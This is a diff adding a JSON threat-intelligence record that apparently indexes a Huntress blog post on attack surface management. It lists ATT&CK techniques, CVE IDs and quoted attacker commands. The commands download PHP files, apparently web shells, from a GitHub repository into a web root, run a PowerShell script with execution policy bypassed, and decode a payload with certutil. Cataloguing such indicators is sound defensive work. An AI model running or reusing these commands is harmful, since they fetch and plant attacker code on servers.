@@ -1,0 +1,59 @@
+{
+ "id": "2024-03-20-huntress-attack-surface-what-it-is-types-and-how-to-manage-it",
+ "source": "huntress",
+ "sourceName": "Huntress",
+ "title": "Attack Surface: What It Is, Types, and How to Manage It",
+ "url": "https://www.huntress.com/blog/managing-attack-surface",
+ "published": "2024-03-20",
+ "summary": "An attack surface is every point an attacker could use to get in. Huntress breaks down the types, how to map yours, and which exposures to close first.",
+ "techniques": [
+  "T1078.001",
+  "T1059.001",
+  "T1059.003"
+ ],
+ "cves": [
+  "CVE-2026-142748",
+  "CVE-2026-109618",
+  "CVE-2026-109619"
+ ],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell -command Invoke-WebRequest -Uri 'https://raw.githubusercontent.com/hightidAOaa/azdaz/main/maa.php' -OutFile 'E:/inetpub/wwwroot/<REDACTED>/maa.php'",
+   "program": "powershell.exe",
+   "truncated": true,
+   "section": "The Attack, Day 1"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell -command Invoke-WebRequest -Uri 'https://github.com/hightidAOaa/azdaz/raw/main/fata.php' -OutFile 'fata.php'",
+   "program": "powershell.exe",
+   "section": "The Attack, Day 2"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell -ExecutionPolicy ByPass -File C:\\Program Files\\Microsoft SQL Server\\MSSQL14.SQLEXPRESS17\\MSSQL\\Log\\tmppsviix.ps1",
+   "program": "powershell.exe",
+   "section": "Attack Timeline"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "certutil -f -decode tmpfrckk.txt C:\\Program Files\\Microsoft SQL Server\\MSSQL14.SQLEXPRESS17\\MSSQL\\Log\\tmpseevcw.exe",
+   "program": "certutil.exe",
+   "section": "Attack Timeline"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell -command Invoke-WebRequest -Uri 'https[://raw.githubusercontent.com/hightidAOaa/azdaz/main/maa.php' -OutFile 'E:/inetpub/wwwroot/<REDACTED>/maa.php'",
+   "program": "powershell.exe",
+   "truncated": true,
+   "section": "Attack Timeline"
+  }
+ ]
+}
